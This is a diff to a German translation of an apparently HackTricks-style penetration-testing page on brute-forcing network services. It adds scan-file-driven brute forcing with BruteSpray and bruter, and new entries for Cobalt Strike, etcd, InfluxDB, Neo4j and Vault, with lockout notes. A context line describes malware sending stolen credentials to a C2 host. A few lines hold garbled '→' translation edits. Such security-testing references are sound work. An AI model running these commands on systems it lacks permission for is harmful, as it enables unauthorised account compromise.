@@ -105,6 +105,19 @@ Die folgenden Verhaltensweisen wurden im Scan-Ablauf der GoBruteforcer-Malware b
 - **Treffer exfiltrieren** über winzige HTTP-GET-Beacons wie `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (Dienstcodes wie `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`) und dabei einen gängigen Browser-User-Agent wiederverwenden, um unauffällig zu bleiben.
 - **phpMyAdmin-Spraying** kann mit `GET /index.php?lang=en` etwa 80 wahrscheinliche Pfade per Brute Force durchprobieren, PMA-Marker erkennen (Theme `pmahomme`/`phpmyadmin.css`/`navigation.php`) und `codemirror.css?v=X.Y.Z` auswerten, um die Authentifizierung zu bestimmen: Versionen `<4.9` akzeptieren GET-Parameter `pma_username`/`pma_password`; Versionen `>=4.9` verwenden POST mit `server=1`, dem CSRF-`token` und denselben Anmeldedaten.
 
+## <span class="translation-source-anchor" id="brute-force-from-scan-files"></span>Brute-Force-Angriffe anhand von Scan-Dateien
+
+Um jeden bei einem Portscan gefundenen Dienst zu testen, anstatt für jeden Dienst ein eigenes Tool zu starten, lesen [BruteSpray](https://github.com/x90skysn3k/brutespray) und [bruter](https://github.com/vflame6/bruter) Nmap-Ausgaben (GNMAP/XML), Nessus- und Nexpose-Ausgaben ein und wählen das Modul für jeden gefundenen Dienst aus.<sup>[[18]](#references)[[19]](#references)</sup>
+
+```bash
+nmap -sV -oA scan 10.0.0.0/24 # writes scan.nmap, scan.gnmap and scan.xml
+
+brutespray -f scan.gnmap -u admin -p passwords.txt
+
+# Unauthenticated-access checks and vendor default credentials, then the built-in default wordlists
+bruter all -n scan.xml --defaults --vulns
+```
+
 ## <span class="translation-source-anchor" id="services"></span>Dienste
 
 Alphabetisch nach Dienstname sortiert.
@@ -146,7 +159,15 @@ legba scylla --username cassandra --password wordlists/passwords.txt --target lo
 [Brute-Force-Tool](https://github.com/vflame6/bruter)
 
 ```bash
-bruter clickhouse -u default -p passwords.txt localhost:9000
+bruter clickhouse -t localhost:9000 -u default -p passwords.txt
+```
+
+### <span class="translation-source-anchor" id="cobalt-strike-team-server"></span>Cobalt Strike-Teamserver
+
+Operatoren verbinden sich mit einem Teamserver über ein gemeinsames Passwort. Es gibt daher keine Benutzernamen zu erraten: Es werden nur Passwörter ausprobiert.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+bruter cobaltstrike -t <IP>:50050 -p passwords.txt
 ```
 
 ### CouchDB
@@ -166,6 +187,12 @@ hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/word
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 9200 http-get /
+```
+
+### etcd
+
+```bash
+bruter etcd -t <IP>:2379 -u root -p passwords.txt
 ```
 
 ### FTP
@@ -220,6 +247,15 @@ hydra -l USERNAME -P /path/to/passwords.txt -f <IP> imap -V
 hydra -S -v -l USERNAME -P /path/to/passwords.txt -s 993 -f <IP> imap -V
 nmap -sV --script imap-brute -p <PORT> <IP>
 legba imap --username user --password data/passwords.txt --target localhost:993
+```
+
+### InfluxDB
+
+Informationen zu nicht authentifiziertem Zugriff und zur tokenbasierten 2.x-API finden Sie unter [Pentesting InfluxDB (8086/TCP)](../network-services-pentesting/8086-pentesting-influxdb.md).
+
+```bash
+# InfluxDB 1.x HTTP API (Basic authentication)
+bruter influxdb -t <IP>:8086 -u admin -p passwords.txt
 ```
 
 ### IRC
@@ -317,6 +353,14 @@ medusa -h <IP/Host> -u <username> -P <password_list> <-f | to stop medusa on fir
 
 #Legba
 legba mysql --username root --password wordlists/passwords.txt --target localhost:3306
+```
+
+### Neo4j
+
+Standardmäßig sperrt Neo4j ein Konto nach drei fehlgeschlagenen Anmeldeversuchen für fünf Sekunden. Ein gesperrtes Konto wird auch mit dem richtigen Passwort abgewiesen, sodass ungedrosselte Rateversuche das gültige Passwort verfehlen können.<sup>[[21]](#references)</sup>
+
+```bash
+bruter neo4j -t <IP>:7687 -u neo4j -p passwords.txt
 ```
 
 ### OracleSQL
@@ -474,7 +518,7 @@ legba smb --target share.company.com --username admin --password data/passwords.
 ### SMPP
 
 ```bash
-bruter smpp -u smppclient1 -p passwords.txt localhost:2775
+bruter smpp -t localhost:2775 -u smppclient1 -p passwords.txt
 ```
 
 ### SMTP
@@ -546,6 +590,15 @@ legba telnet \
     --single-match # this option will stop the program when the first valid pair of credentials will be found, can be used with any plugin
 ```
 
+### Vault (HashiCorp)
+
+Die Benutzersperre von Vault ist standardmäßig für die Authentifizierungsmethoden `userpass`, `ldap` und `approle` aktiviert: Nach 5 fehlgeschlagenen Anmeldeversuchen wird der Benutzer für 15 Minuten gesperrt. Ein gesperrter Benutzer kann sich erst wieder anmelden, wenn die Sperre abgelaufen ist.<sup>[[22]](#references)</sup>
+
+```bash
+# userpass auth method at its default mount
+bruter vault -t <IP>:8200 -u users.txt -p passwords.txt
+```
+
 ### VNC
 
 ```bash
@@ -577,11 +630,11 @@ crackmapexec winrm <IP> -d <Domain Name> -u usernames.txt -p passwords.txt
 - [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?) (MD5 und SHA1)
 - [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (MSCHAPv2/PPTP-VPN/NetNTLMv1 mit oder ohne ESS/SSP und mit beliebigem Challenge-Wert)
 - [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (Hashes, WPA2-Mitschnitte und Archive: MSOffice, ZIP, PDF ...)
-- [https://crackstation.net/](https://crackstation.net) (Hashes)
+- [https://crackstation.net/](https://crackstation.net) (Hashes) → (Hashwerte)
 - [https://md5decrypt.net/](https://md5decrypt.net) (MD5)
 - [https://gpuhash.me/](https://gpuhash.me) (Hashes und Datei-Hashes)
-- [https://hashes.org/search.php](https://hashes.org/search.php) (Hashes)
-- [https://www.cmd5.org/](https://www.cmd5.org) (Hashes)
+- [https://hashes.org/search.php](https://hashes.org/search.php) (Hashes) → (Hashwerte)
+- [https://www.cmd5.org/](https://www.cmd5.org) (Hashes) → (Hashwerte)
 - [https://hashkiller.co.uk/Cracker](https://hashkiller.co.uk/Cracker) (MD5, NTLM, SHA1, MySQL5, SHA256, SHA512)
 - [https://www.md5online.org/md5-decrypt.html](https://www.md5online.org/md5-decrypt.html) (MD5)
 - [http://reverse-hash-lookup.online-domain-tools.com/](http://reverse-hash-lookup.online-domain-tools.com)
@@ -1039,5 +1092,10 @@ Hashes gängiger Anwendungen knacken
 - [14] [Neuerungen in hate_crack seit Version 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
 - [15] [LLM-Zielrichtlinie von hate_crack](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [Verwendung von bkcrack](https://github.com/kimci86/bkcrack/blob/master/readme.md)
-- [17] [Tutorial zu bkcrack mit bekanntem Klartext](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [17] [bkcrack-Tutorial zum Known-Plaintext-Angriff](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [18] [BruteSpray-Repository und Verwendung](https://github.com/x90skysn3k/brutespray)
+- [19] [bruter-Repository und Verwendung](https://github.com/vflame6/bruter)
+- [20] [Cobalt-Strike-Benutzerhandbuch: Team Server starten](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/welcome_starting-cs-team-server.htm)
+- [21] [Neo4j-Konfigurationseinstellungen: `dbms.security.auth_max_failed_attempts` und `dbms.security.auth_lock_time`](https://neo4j.com/docs/operations-manual/current/configuration/configuration-settings/#config_dbms.security.auth_max_failed_attempts)
+- [22] [Vault-Benutzersperre](https://developer.hashicorp.com/vault/docs/concepts/user-lockout)
 {{#include ../banners/hacktricks-training.md}}
